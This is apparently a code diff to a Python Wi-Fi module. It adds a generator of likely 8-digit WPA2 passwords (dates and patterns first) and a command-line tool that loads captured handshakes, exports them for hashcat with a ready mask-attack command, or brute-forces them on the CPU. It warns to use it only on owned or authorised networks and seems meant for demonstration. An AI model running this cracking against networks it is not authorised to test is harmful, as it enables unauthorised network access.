@@ -181,6 +181,53 @@ def iter_wordlist(path: str) -> Iterator[str]:
                 yield w
 
 
+EIGHT_DIGIT_TOTAL = 100_000_000   # 10^8: every code from 00000000 to 99999999
+
+
+def _high_prob_8digit() -> Iterator[str]:
+    """The 8-digit codes people actually choose, most-likely first: trivial patterns,
+    repeated digits, then every calendar date in the three common orderings. These are
+    a tiny slice of the 100-million space, so trying them first means a date-based
+    password — by far the most common 8-digit Wi-Fi choice — falls in seconds."""
+    import datetime
+    for s in ("12345678", "87654321", "12344321", "11223344", "10203040",
+              "12121212", "10101010", "11112222", "12341234", "13131313",
+              "12348765", "98765432", "01234567", "00001111", "19999999"):
+        yield s
+    for d in range(10):                        # 00000000 … 99999999 (all one digit)
+        yield str(d) * 8
+    day = datetime.date(1940, 1, 1)
+    end = datetime.date(2035, 12, 31)
+    step = datetime.timedelta(days=1)
+    while day <= end:
+        dd, mm, yyyy = f"{day.day:02d}", f"{day.month:02d}", f"{day.year:04d}"
+        yield dd + mm + yyyy                    # DDMMYYYY  (most common outside the US)
+        yield mm + dd + yyyy                    # MMDDYYYY  (US ordering)
+        yield yyyy + mm + dd                    # YYYYMMDD  (ISO)
+        day += step
+
+
+def iter_8digit(dates_first: bool = True) -> Iterator[str]:
+    """Yield every 8-digit numeric Wi-Fi password (00000000 … 99999999), lazily.
+
+    With dates_first (the default) the high-probability codes above are tried first and
+    then skipped during the full sweep, so nothing is tested twice. The whole space is
+    EIGHT_DIGIT_TOTAL candidates — feed that as ``total`` to WifiCracker for the bar."""
+    if not dates_first:
+        for n in range(EIGHT_DIGIT_TOTAL):
+            yield f"{n:08d}"
+        return
+    seen: set = set()
+    for s in _high_prob_8digit():
+        if s not in seen:
+            seen.add(s)
+            yield s
+    for n in range(EIGHT_DIGIT_TOTAL):
+        s = f"{n:08d}"
+        if s not in seen:
+            yield s
+
+
 class WifiCracker:
     """Runs a dictionary attack against a Handshake in a background thread, reporting
     progress so the GUI can animate it. Same shape as the relay's PIN brute force."""
@@ -246,3 +293,54 @@ class WifiCracker:
             self.on_log(f"[wifi] password not in the wordlist ({self.tries:,} tries, "
                         f"{self.secs:.1f}s) - a strong passphrase holds")
         return self.found
+
+
+def _main(argv=None) -> int:
+    """CLI: export a hashcat .hc22000 file, or run the CPU 8-digit sweep.
+
+    Examples:
+      # make a file for hashcat from your own hotspot's SSID + password
+      python -m mimic.wifi --ssid "MyHotspot" --password 48291047 --export target.hc22000
+      # then on a GPU:  hashcat -m 22000 -a 3 target.hc22000 ?d?d?d?d?d?d?d?d
+
+      # CPU 8-digit sweep against a captured file (dates first; slow for random codes)
+      python -m mimic.wifi --in capture.hc22000 --crack8
+    """
+    import argparse
+    p = argparse.ArgumentParser(
+        prog="python -m mimic.wifi",
+        description="WPA2 handshake tools. Only use on a network you own or are authorised to test.")
+    p.add_argument("--in", dest="infile", metavar="FILE", help="read handshake(s) from a .hc22000 file")
+    p.add_argument("--ssid", help="network name, to synthesise a handshake (with --password)")
+    p.add_argument("--password", help="known password (own/lab network only) to synthesise the handshake")
+    p.add_argument("--export", metavar="FILE", help="write the handshake as a hashcat .hc22000 line to FILE")
+    p.add_argument("--crack8", action="store_true",
+                   help="CPU brute force of every 8-digit code, dates first (slow — use hashcat for random)")
+    a = p.parse_args(argv)
+
+    if a.infile:
+        hss = load_22000(a.infile)
+    elif a.ssid and a.password:
+        hss = [make_handshake(a.password, a.ssid)]
+    else:
+        p.error("give --in FILE, or both --ssid and --password")
+        return 2
+
+    if a.export:
+        with open(a.export, "w", encoding="utf-8") as f:
+            for hs in hss:
+                f.write(to_22000(hs) + "\n")
+        print(f"wrote {a.export}  ({len(hss)} line{'' if len(hss)==1 else 's'})")
+        print(f"crack on a GPU:  hashcat -m 22000 -a 3 {a.export} ?d?d?d?d?d?d?d?d")
+    if a.crack8:
+        cr = WifiCracker(hss, iter_8digit(), EIGHT_DIGIT_TOTAL, on_log=print)
+        cr.run()
+        print("found:", cr.found or "(not an 8-digit code)")
+    if not a.export and not a.crack8:
+        for hs in hss:
+            print(to_22000(hs))
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(_main())
